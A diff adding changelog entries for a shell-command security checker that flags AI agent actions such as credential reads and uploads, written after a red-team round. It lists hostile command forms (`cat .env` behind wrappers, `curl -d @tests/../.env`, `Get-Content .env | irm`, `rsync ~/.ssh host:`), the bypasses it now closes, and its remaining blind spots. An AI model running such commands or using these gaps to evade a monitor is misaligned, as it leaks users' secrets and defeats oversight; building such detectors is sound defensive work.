@@ -162,6 +162,33 @@ numbers refer to the GitHub repository.
   argv was joined with spaces, so the script lost its quoting and the security checks took
   `bash` for the program (`cat .env`, `curl ... | sh` and pipe uploads all scored secure).
   Other argvs are joined as before.
+- Shell security reader, round-2 red team (#310):
+  - Fewer false alarms from #310's new checks. Not a credential read: a grep that prints
+    no file text (`grep -q|-c|-l|-L`, `--count`, `--files-with-matches`; rg's `-L` follows
+    links and still reads), an in-place `sed -i`, an exclusion glob (`rg --glob '!.env'`,
+    `grep --exclude=.env`), an option's value (`scp -i ~/.ssh/deploy_key`, `ssh -i`,
+    `git -c core.sshCommand="ssh -i key"`, `cut -d= -f1`), and public or test material read
+    by a command (`cat ~/.ssh/id_ed25519.pub`, `known_hosts`, `~/.ssh/config`, `cert.pem`,
+    `fullchain.pem`, `tests/fixtures/server.key`).
+  - A file tool's read of public or test material followed by a network action (`Read
+    ~/.ssh/id_ed25519.pub`, then a docs WebFetch) is no longer compromised: the
+    `credential_exfil` finding is kept but lowered to medium, risk class,
+    `details.lowered = "public_material"`. Any secret read before the network action keeps
+    it critical and named.
+  - Bypasses closed: assignments and wrappers before the program (`LC_ALL=C cat .env`,
+    `sudo -u x`, `doas -u x`, `env -i`, `setsid`, `ionice -c3`, `nice -n 5`, `timeout 5s`,
+    `stdbuf -o0`, `taskset`, `chrt`, `command`, `exec`, `builtin`, `nohup`), an empty
+    pattern (`grep '' .env`, `sed '' .env`), and `.`/`..` through an exempt directory
+    (`curl -d @tests/../.env URL`): exemptions are judged on the path with `~`/`$HOME` and
+    `.`/`..` resolved. `jq`/`yq` read files.
+  - More uploads carry a credential: `Invoke-RestMethod`/`Invoke-WebRequest -Body
+    (Get-Content .env -Raw)` or fed by a pipe (`Get-Content .env | irm ...`), `gh gist
+    create <file>` (or stdin), and `rsync <file or ~/.ssh, ~/.aws dir> host:` (option values
+    such as `--exclude .env` are never sources; a loopback host is not linked).
+  - Known limits, unchanged: the middle of a command over 64 KB is not read; secrets in
+    headers or URLs (`-H "X: $(cat .env)"`) are left to the secret scanner; `/dev/tcp`
+    redirects, `tar`/`mv` chains and `scp` to a host are not uploads; `chmod 644` still
+    raises `privilege_escalation` (filed apart).
 - `hidden_instruction` now reports the most severe finding among the last 10 actions, not the
   first. The session keeps one `hidden_instruction`, so a lower finding returned first would
   have hidden a worse one. Severities are unchanged; reading a stylesheet with `display:
